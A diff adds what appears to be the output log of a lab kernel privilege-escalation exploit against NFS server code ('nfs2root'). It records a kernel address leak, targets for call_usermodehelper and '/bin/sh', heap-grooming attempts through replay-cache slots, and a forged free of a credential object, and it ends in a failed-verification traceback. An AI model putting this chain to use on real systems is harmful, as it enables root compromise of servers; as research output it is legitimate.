@@ -1,0 +1,109 @@
+[P0] _text=0xffffffff93c00000 (the only oracle value) -> call_usermodehelper_exec_work=0xffffffff93c9cdc0  /bin/sh=0xffffffff94c753d1
+[P0] cross-check: kallsyms says 0xffffffff93c9cdc0 (MATCH)
+[P0] cross-check: rodata at /bin/sh offset = b'/bin/sh\x00p'
+[P0] RECLAIM_COMPLETE -> 0/OK
+[P0] OPEN sanity -> 0/OK
+[v00] sid=4ca10a6bb6343d143300 t=0.3s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [11]
+   arm w=0 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=11 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=29 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 29, group_infos seen 0, ours 0)
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(1) is not a slot of this session -> next writer
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(2) is not a slot of this session -> next writer
+   no window: no usable writer in 3 tries
+[v01] sid=4ca10a6bb6343d146400 t=0.5s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [9]
+   arm w=0 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=9 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=9 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 9, group_infos seen 0, ours 0)
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots [20]
+   arm w=1 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=20 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=17 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 17, group_infos seen 0, ours 0)
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(2) is not a slot of this session -> next writer
+   no window: no usable writer in 3 tries
+[v02] sid=4ca10a6bb6343d149500 t=0.8s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(0) is not a slot of this session -> next writer
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots [12]
+   arm w=1 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=12 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=12 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 12, group_infos seen 0, ours 0)
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(2) is not a slot of this session -> next writer
+   no window: no usable writer in 3 tries
+[v03] sid=4ca10a6bb6343d14c600 t=3.3s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [17]
+   arm w=0 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=17 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=35 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 35, group_infos seen 0, ours 0)
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots [12]
+   arm w=1 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=12 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=3 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 3, group_infos seen 0, ours 0)
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(2) is not a slot of this session -> next writer
+   no window: no usable writer in 3 tries
+[v04] sid=4ca10a6bb6343d14f700 t=3.8s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [21]
+   arm w=0 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=21 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=22 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 22, group_infos seen 0, ours 0)
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(1) is not a slot of this session -> next writer
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots [12]
+   arm w=2 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=12 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=3 ; group_infos seen 0 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 3, group_infos seen 0, ours 0)
+   no window: no usable writer in 3 tries
+[v05] sid=4ca10a6bb6343d142801 t=5.3s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [17]
+   arm w=0 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=17 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=11 ; group_infos seen 46 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 11, group_infos seen 46, ours 0)
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(1) is not a slot of this session -> next writer
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(2) is not a slot of this session -> next writer
+   no window: no usable writer in 3 tries
+[v06] sid=4ca10a6bb6343d145901 t=7.5s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(0) is not a slot of this session -> next writer
+   w=1 mark=10067/CONN_NOT_BOUND -> marked slots []
+   Succ(1) is not a slot of this session -> next writer
+   w=2 mark=10067/CONN_NOT_BOUND -> marked slots [13]
+   arm w=2 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=13 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=12 ; group_infos seen 42 (ours 0) ; 0 votes
+   [!] leak-only analysis rejected: no (slot cr_group_info, group_info offset) vote (visible slots 12, group_infos seen 42, ours 0)
+   no window: no usable writer in 3 tries
+[v07] sid=4ca10a6bb6343d148a01 t=7.7s
+   w=0 mark=10067/CONN_NOT_BOUND -> marked slots [15]
+   arm w=0 (seq 3,4) st 0/OK/10067/CONN_NOT_BOUND ; replay t=15 seqid 0x532700 -> 11002/REPLAY_CACHE
+   blob 4096 bytes ; J=23 ; group_infos seen 18 (ours 18) ; 414 votes
+   win_base=0xffff9084042e3707 (t at page off 0x6c0, votes {'0xffff9084042e1007': 2, '0xffff9084042e0f07': 3, '0xffff9084042e0e87': 4, '0xffff9084042e0e07': 4, '0xffff9084042e0dc7': 3, '0xffff9084042e0d87': 3, '0xffff9084042e0d47': 3, '0xffff9084042e0d07': 4, '0xffff9084042e0cc7': 3, '0xffff9084042e0c87': 4, '0xffff9084042e0c47': 4, '0xffff9084042e0c07': 3, '0xffff9084042e0b87': 4, '0xffff9084042e0b07': 3, '0xffff9084042e0ac7': 2, '0xffff9084042e0a47': 3, '0xffff9084042e0a07': 3, '0xffff9084042e09c7': 2, '0xffff9084042e0f47': 3, '0xffff9084042e0e47': 3, '0xffff9084042e0bc7': 3, '0xffff9084042e0b47': 2, '0xffff9084042e0987': 3, '0xffff9084042e0947': 2, '0xffff9084042e0907': 2, '0xffff9084042e0f87': 2, '0xffff9084042e0a87': 1, '0xffff9084042e41c7': 2, '0xffff9084042e40c7': 3, '0xffff9084042e4047': 3, '0xffff9084042e3fc7': 5, '0xffff9084042e3f87': 3, '0xffff9084042e3f47': 5, '0xffff9084042e3f07': 4, '0xffff9084042e3ec7': 5, '0xffff9084042e3e87': 4, '0xffff9084042e3e47': 3, '0xffff9084042e3e07': 3, '0xffff9084042e3dc7': 4, '0xffff9084042e3d47': 4, '0xffff9084042e3cc7': 5, '0xffff9084042e3c87': 3, '0xffff9084042e3c07': 3, '0xffff9084042e3bc7': 4, '0xffff9084042e3b87': 5, '0xffff9084042e0707': 2, '0xffff9084042e0607': 4, '0xffff9084042e0587': 3, '0xffff9084042e0507': 4, '0xffff9084042e04c7': 4, '0xffff9084042e0487': 3, '0xffff9084042e0447': 3, '0xffff9084042e0407': 2, '0xffff9084042e03c7': 3, '0xffff9084042e0387': 2, '0xffff9084042e0347': 2, '0xffff9084042e0307': 3, '0xffff9084042e0287': 3, '0xffff9084042e0207': 2, '0xffff9084042e01c7': 2, '0xffff9084042e0147': 2, '0xffff9084042e0107': 1, '0xffff9084042e00c7': 1, '0xffff9084042e3887': 7, '0xffff9084042e3787': 7, '0xffff9084042e3707': 8, '0xffff9084042e3687': 7, '0xffff9084042e3647': 5, '0xffff9084042e3607': 4, '0xffff9084042e35c7': 3, '0xffff9084042e3587': 4, '0xffff9084042e3547': 4, '0xffff9084042e3507': 3, '0xffff9084042e34c7': 3, '0xffff9084042e3487': 3, '0xffff9084042e3407': 3, '0xffff9084042e3387': 1, '0xffff9084042e3347': 1, '0xffff9084042e32c7': 1, '0xffff9084042e3287': 1, '0xffff9084042e3247': 1, '0xffff9084042e0847': 2, '0xffff9084042e0747': 2, '0xffff9084042e06c7': 1, '0xffff9084042e0647': 1, '0xffff9084042e05c7': 2, '0xffff9084042e0547': 3, '0xffff9084042e0247': 2, '0xffff9084042e1187': 2, '0xffff9084042e1087': 2, '0xffff9084042e0ec7': 1, '0xffff9084042e4287': 2, '0xffff9084042e4187': 2, '0xffff9084042e4107': 2, '0xffff9084042e4087': 2, '0xffff9084042e4007': 3, '0xffff9084042e3d87': 2, '0xffff9084042e3c47': 5, '0xffff9084042e4247': 2, '0xffff9084042e4147': 2, '0xffff9084042e3d07': 3, '0xffff9084042e1447': 1, '0xffff9084042e1347': 1, '0xffff9084042e12c7': 1, '0xffff9084042e1247': 1, '0xffff9084042e1207': 1, '0xffff9084042e11c7': 1, '0xffff9084042e1147': 1, '0xffff9084042e1107': 1, '0xffff9084042e10c7': 1, '0xffff9084042e1047': 1, '0xffff9084042e0fc7': 1, '0xffff9084042e3b47': 3, '0xffff9084042e3ac7': 5, '0xffff9084042e3a87': 6, '0xffff9084042e3a47': 5, '0xffff9084042e3a07': 6, '0xffff9084042e39c7': 4, '0xffff9084042e3987': 5, '0xffff9084042e3947': 6, '0xffff9084042e3907': 6, '0xffff9084042e38c7': 5, '0xffff9084042e3847': 5, '0xffff9084042e37c7': 8, '0xffff9084042e36c7': 5, '0xffff9084042e0787': 2, '0xffff9084042e0687': 2, '0xffff9084042e0187': 1, '0xffff9084042e3807': 6, '0xffff9084042e3747': 5, '0xffff9084042e3447': 3, '0xffff9084042e33c7': 1, '0xffff9084042e08c7': 1, '0xffff9084042e0887': 1, '0xffff9084042e0807': 1, '0xffff9084042e07c7': 1, '0xffff9084042e3b07': 3, '0xffff9084042e4507': 1, '0xffff9084042e4407': 1, '0xffff9084042e4387': 1, '0xffff9084042e4307': 1, '0xffff9084042e42c7': 1, '0xffff9084042e4207': 1}, grid ok) ; next page at blob+0x8f9 = 0xffff9084042e4000
+   watched page: 28 chunks visible ; gi=18 (ours=18, run=0) conn=0 slot-shaped=1 other=9
+   triple G/G+0x40/G+0x80 = ['0xffff9084042e4240', '0xffff9084042e4280', '0xffff9084042e42c0'] gid idx [27, 4, 21]
+   [xk] armed slot idx 15 kcore off 0x6c0 (leak 0x6c0) MATCH ; seqid kcore 0x1 (leak 0x532700) MISMATCH
+   [xk] win_base kcore 0xffff9084042e3707 (leak 0xffff9084042e3707) MATCH ; next page kcore 0xffff9084042e4000
+   [xk] 18/18 leaked group_info heads byte-identical to kcore
+   *** usable watched page -> running the end-game ***
+   watched page: 28 chunks ; 18 group_infos (18 of this victim) ; 0 conns
+   step2: G=0xffff9084042e4240 S=0xffff9084042e4280 T=0xffff9084042e42c0 (gid idx [27, 4, 21] ; bases ['0x3e438', '0x3e438', '0x3e438'])
+   step3a: build vehicles (before any kfree)
+Vg| vehicle 4ca10a6bb6343d14 slots=8 pairs=[(5, 6)]
+Vf| vehicle 4ca10a6bb6343d14 slots=16 pairs=[(5, 3), (6, 14), (8, 13)]
+Vs0| vehicle 4ca10a6bb6343d14 slots=8 pairs=[(6, 5)]
+Vs1| vehicle 4ca10a6bb6343d14 slots=8 pairs=[(4, 3)]
+freeG| forge slot[5] -> slot[6] cr_principal=0xffff9084042e4240 st=0/OK probe=NO
+Traceback (most recent call last):
+  File "/home/lab/nfs2root/experiments/watch_agent.py", line 1138, in mode_run
+    res = run_chain(a, ch, s, w, L, xk)
+  File "/home/lab/nfs2root/experiments/watch_agent.py", line 1460, in run_chain
+    forge_free(ch, log, Vg, Vg[1], [G], "freeG")
+  File "/home/lab/nfs2root/experiments/watch_agent.py", line 1333, in forge_free
+    raise RuntimeError("%s: forge verification failed" % tag)
+RuntimeError: freeG: forge verification failed
+[*] chain: ok=False why=RuntimeError('freeG: forge verification failed') proof=None ; total 7.7s
